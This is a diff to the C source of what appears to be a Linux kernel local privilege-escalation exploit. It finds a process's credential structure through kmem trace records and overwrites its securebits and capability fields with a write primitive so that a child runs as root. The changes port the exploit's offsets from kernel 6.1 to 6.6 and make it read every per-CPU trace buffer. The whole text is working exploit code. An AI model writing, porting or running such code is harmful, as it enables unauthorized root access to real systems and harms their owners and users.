@@ -3,7 +3,7 @@
  *
  * prepare_creds() allocates the committed cred with
  * kmem_cache_alloc(cred_jar).  A fork+exec child therefore leaves a record in
- * the kmem ring with the 6.1 layout timer-native uses:
+ * the kmem ring with the layout timer-native uses (6.6 record size 0x38):
  *
  *   pid @ i-4, site @ i, ptr @ i+8, req @ i+16 (0xb8), alloc @ i+24 (0xc0)
  *
@@ -151,7 +151,9 @@ int discover_cred(int cpu, unsigned char *raw, size_t cap,
             wlog("[!] cred: go write failed\n");
         usleep(50000);
         trace_stop();
-        n = trace_read(cpu, raw, cap);
+        /* The child's exec can run on any CPU, so read every per-CPU buffer
+         * instead of only the pinned one. */
+        n = trace_read_all(raw, cap);
         hits = n > 0 ? scan_cred(raw, (size_t)n, (int)p, &site, &cred) : 0;
         if (n > 0)
             (void)scan_task(raw, (size_t)n, (int)getpid(), &task);
@@ -196,9 +198,7 @@ int discover_cred(int cpu, unsigned char *raw, size_t cap,
  * words once, then the caller wakes the child and reads its report; a lost
  * store shows up as a non-zero uid in that report and is named there.
  */
-/* securebits is the only cred field the profile does not already define
- * (cap_bset is CRED_CAP_BSET in target.h). */
-#define CRED_SECUREBITS 0x24U
+/* CRED_SECUREBITS comes from target.h: 0x24 on 6.1, 0x28 on 6.6. */
 
 static int patch_cred_once(unsigned long long cred, int spray)
 {
@@ -234,9 +234,9 @@ int patch_cred(unsigned long long cred, int spray)
     (void)patch_cred_once(cred, spray);
     /*
      * SECBIT_NOROOT must be clear before the next exec.  A zero word at
-     * cred+0x24 clears securebits and cap_inheritable; the kernel then
-     * rebuilds permitted/effective from cap_bset for a uid-0 exec.
-     * cap_bset itself is set by the EV_PWR chain after this returns.
+     * cred+CRED_SECUREBITS clears securebits (and, on 6.1, cap_inheritable);
+     * the kernel then rebuilds permitted/effective from cap_bset for a uid-0
+     * exec.  cap_bset itself is set by the EV_PWR chain after this returns.
      */
     (void)write_store_retry(cred + CRED_SECUREBITS, 1, spray, "cap.securebits");
     return 0;
